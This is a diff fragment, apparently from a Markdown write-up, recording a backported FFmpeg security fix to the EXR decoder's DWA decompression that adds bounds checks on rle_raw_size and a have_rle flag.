+回移上游 0d9c003d（patch.diff 已按树内行号重排，git apply --check 通过）：have_rle 标志替代 rle_raw_data 非空判定、rle_raw_size>INT_MAX 拒绝、2LL*xsize*ysize>rle_raw_size 拒绝。
+
+**修复补丁**（`patch.diff`）：
+```diff
+diff --git a/libavcodec/exr.c b/libavcodec/exr.c
+--- a/libavcodec/exr.c
++++ b/libavcodec/exr.c
+@@ -993,6 +993,7 @@ static int dwa_uncompress(const EXRContext *s, const uint8_t *src, int compresse
+     const int dc_h = td->ysize >> 3;
+     GetByteContext gb, agb;
+     int skip, ret;
++    int have_rle = 0;
+
+     if (compressed_size <= 88)
+         return AVERROR_INVALIDDATA;
+@@ -1015,6 +1016,11 @@ static int dwa_uncompress(const EXRContext *s, const uint8_t *src, int compresse
+     )
+         return AVERROR_INVALIDDATA;
+
++    if ((uint64_t)rle_raw_size > INT_MAX) {
++        avpriv_request_sample(s->avctx, "Too big rle_raw_size");
++        return AVERROR_INVALIDDATA;
++    }
++
+     bytestream2_init(&gb, src + 88, compressed_size - 88);
+     skip = bytestream2_get_le16(&gb);
+     if (skip < 2)
+@@ -1085,6 +1091,9 @@ static int dwa_uncompress(const EXRContext *s, const uint8_t *src, int compresse
+     if (rle_raw_size > 0 && rle_csize > 0 && rle_usize > 0) {
+         unsigned long dest_len = rle_usize;
+
++        if (2LL * td->xsize * td->ysize > rle_raw_size)
++            return AVERROR_INVALIDDATA;
++
+         av_fast_padded_malloc(&td->rle_data, &td->rle_size, rle_usize);
+         if (!td->rle_data)
+             return AVERROR(ENOMEM);
+@@ -1101,6 +1110,8 @@ static int dwa_uncompress(const EXRContext *s, const uint8_t *src, int compresse
+         if (ret < 0)
+             return ret;
+         bytestream2_skip(&gb, rle_csize);
++
++        have_rle = 1;
+     }
+
+     bytestream2_init(&agb, td->ac_data, ac_count * 2);
+@@ -1159,7 +1170,7 @@ static int dwa_uncompress(const EXRContext *s, const uint8_t *src, int compresse
+     if (s->nb_channels < 4)
+         return 0;
+
+-    for (int y = 0; y < td->ysize && td->rle_raw_data; y++) {
++    for (int y = 0; y < td->ysize && have_rle; y++) {
+         uint32_t *ao = ((uint32_t *)td->uncompressed_data) + y * td->xsize * s->nb_channels;
+         uint8_t *ai0 = td->rle_raw_data + y * td->xsize;
+         uint8_t *ai1 = td->rle_raw_data + y * td->xsize + rle_raw_size / 2;
 
 ```
 
